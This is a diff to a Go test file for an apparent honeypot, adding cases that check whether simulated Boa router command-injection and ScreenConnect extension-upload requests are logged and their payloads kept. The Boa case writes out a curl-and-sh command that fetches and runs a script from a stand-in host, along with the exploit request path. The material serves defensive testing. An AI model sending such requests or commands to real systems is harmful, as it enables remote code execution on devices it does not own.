@@ -6,6 +6,7 @@ import (
 	"encoding/base64"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strings"
 	"sync"
 	"testing"
@@ -187,6 +188,29 @@ return (async () => { const cp = require('child_process'); return cp.execSync('i
 	})
 	if got, ok := col.find("inline.sh"); !ok || !strings.Contains(got, "chmod +x /tmp/s") {
 		t.Errorf("http inline.sh = (%q, %v) (all=%v)", got, ok, col.names())
+	}
+
+	// 6. A Boa bypass aimed at this non-router persona still logs the command
+	//    and sends the substantial extracted shell payload through OnSample.
+	boaCommand := "curl -fsSL http://198.51.100.7/drop.sh -o /tmp/drop.sh; sh /tmp/drop.sh"
+	boaBody := url.Values{"submit-url": {"/syscmd.asp"}, "sysCmd": {boaCommand}, "save": {"Apply"}}.Encode()
+	req = httptest.NewRequest(http.MethodPost, "/boaform/adminformLogout//boaform/admin/formSysCmd", strings.NewReader(boaBody))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	req.RemoteAddr = "198.51.100.60:40008"
+	srv.ServeHTTP(httptest.NewRecorder(), req)
+	if got, ok := col.find("boa-command.sh"); !ok || got != boaCommand {
+		t.Errorf("boa-command.sh = (%q, %v), want %q (all=%v)", got, ok, boaCommand, col.names())
+	}
+
+	// 7. ScreenConnect extension bodies are retained even when the active
+	//    persona is not Windows and the simulated service rejects auth.
+	screenPayload := "PK\x03\x04" + strings.Repeat("screenconnect-extension-payload", 3)
+	req = httptest.NewRequest(http.MethodPost, "/Services/ExtensionService.ashx/InstallExtension", strings.NewReader(screenPayload))
+	req.Header.Set("Content-Type", "application/octet-stream")
+	req.RemoteAddr = "198.51.100.60:40009"
+	srv.ServeHTTP(httptest.NewRecorder(), req)
+	if got, ok := col.find("screenconnect-upload.bin"); !ok || got != screenPayload {
+		t.Errorf("screenconnect-upload.bin = (%q, %v), want payload (all=%v)", got, ok, col.names())
 	}
 }
 
